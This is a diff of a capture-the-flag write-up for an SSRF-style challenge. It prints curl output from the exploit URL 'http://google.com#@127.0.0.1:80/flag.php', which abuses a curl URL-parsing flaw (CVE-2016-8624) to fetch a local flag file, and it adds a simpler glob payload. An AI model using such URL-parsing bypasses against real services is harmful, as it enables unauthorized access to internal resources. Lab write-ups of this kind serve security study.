@@ -23,4 +23,4 @@ Here is my exploit url
 Here is the result
 > Hacker detected [Connected to 127.0.0.1 (127.0.0.1) port 80 (#0) * Server auth using Basic with user 'google.com#' > GET /flag.php HTTP/1.1 > Host: 127.0.0.1 > Authorization: Basic Z29vZ2xlLmNvbSM6 > User-Agent: curl/7.50.1 > Accept: */* > < HTTP/1.1 200 OK < Date: Mon, 07 Nov 2016 08:37:17 GMT < Server: Apache/2.4.18 (Ubuntu) < Content-Length: 48 < Content-Type: text/html; charset=UTF-8 < { [48 bytes data] 100 48 100 48 0 0 8856 0 --:--:-- --:--:-- --:--:-- 12000 * Connection #0 to host 127.0.0.1 left intact --_curl_--http://google.com#@127.0.0.1:80/flag.php 127.0.0.1 SVATTT{would_you_prefer_cURL_or_wget?} [2/2]: http://google.com#@127.0.0.1:80/flah.php --> * Found bundle for host 127.0.0.1: 0x81283e40 [can pipeline] * Re-using existing connection! (#0) with host 127.0.0.1 * Connected to 127.0.0.1 (127.0.0.1)]!
 
-
+#edit1: it's seem that the CVE-2016-8624 is not really need to get the flag of this challenge. only with payload http://127.0.0.1/fla[g-h].php is enough -_-.. wondering why
